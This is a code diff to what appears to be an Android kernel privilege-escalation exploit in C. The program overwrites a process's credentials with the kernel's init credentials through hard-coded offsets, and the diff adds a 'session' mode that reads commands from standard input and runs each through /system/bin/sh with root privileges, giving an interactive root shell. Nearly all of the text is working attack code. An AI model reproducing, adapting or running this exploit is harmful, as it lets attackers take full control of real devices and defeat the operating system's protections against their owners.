@@ -1402,6 +1402,7 @@ int main(int argc, char **argv)
     else if (argc > 1 && !strcmp(argv[1], "spinonly")) g_probe = 19;
     else if (argc > 1 && !strcmp(argv[1], "credcheck")) g_probe = 7;
     else if (argc > 1 && !strcmp(argv[1], "cred2")) g_probe = 97;
+    else if (argc > 1 && !strcmp(argv[1], "session")) g_probe = 96;
     else if (argc > 1 && !strcmp(argv[1], "ladder")) g_probe = 22;
     else if (argc > 1 && !strcmp(argv[1], "execsh")) g_probe = 23;
     else if (argc > 1 && !strcmp(argv[1], "sudo")) g_probe = 24;
@@ -1773,6 +1774,8 @@ int main(int argc, char **argv)
                  g_lock = g_task + MUNCH_FAKE_LOCK1_OFF; break;
         case 97: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;
                  g_lock = g_task + MUNCH_FAKE_LOCK2_OFF; break;
+        case 96: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;
+                 g_lock = g_task + MUNCH_FAKE_LOCK2_OFF; break;
         case 19: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;  break;
         case 22: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;  break;
         case 23: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;  break;
@@ -2071,7 +2074,7 @@ int main(int argc, char **argv)
     }
 
     mark("after-write");
-    if (g_probe == 97) {
+    if (g_probe == 97 || g_probe == 96) {
         /* Both real_cred and cred now point at init_cred. Avoid the inherited
          * setresgid/setresuid cleanup (which panics with the collateral gid)
          * and prove the root credential by forking directly from this process. */
@@ -2079,6 +2082,7 @@ int main(int argc, char **argv)
         int st = 0;
         char rb[128];
         mark("root-cred-pair-active");
+        if (getenv("MUNCH_TRY_REPAIR")) {
         /* setgroups() panics on the collateral-corrupted group_info state;
          * leave supplementary groups alone in this experiment. */
         errno = 0;
@@ -2094,6 +2098,33 @@ int main(int argc, char **argv)
             mark(rb);
         }
         mark("repair-done");
+        }
+        if (g_probe == 96) {
+            char line[1024];
+            mark("session-ready");
+            while (fgets(line, sizeof(line), stdin)) {
+                pid_t cp;
+                int cs = 0;
+                size_t ll = strlen(line);
+                while (ll && (line[ll - 1] == '\n' || line[ll - 1] == '\r')) line[--ll] = 0;
+                if (!ll) continue;
+                printf("[session-cmd] %s\n", line);
+                fflush(stdout);
+                cp = fork();
+                if (cp == 0) {
+                    execl("/system/bin/sh", "sh", "-c", line, (char *)0);
+                    _exit(127);
+                }
+                if (cp > 0) waitpid(cp, &cs, 0);
+                printf("[session-exit] status=0x%x\n", cs);
+                fflush(stdout);
+                snprintf(rb, sizeof(rb), "session-exit status=0x%x", cs);
+                mark(rb);
+                if (!strcmp(line, "exit")) break;
+            }
+            mark("session-eof");
+            for (;;) pause();
+        }
         ch = fork();
         if (ch == 0) {
             execl("/system/bin/id", "id", (char *)0);
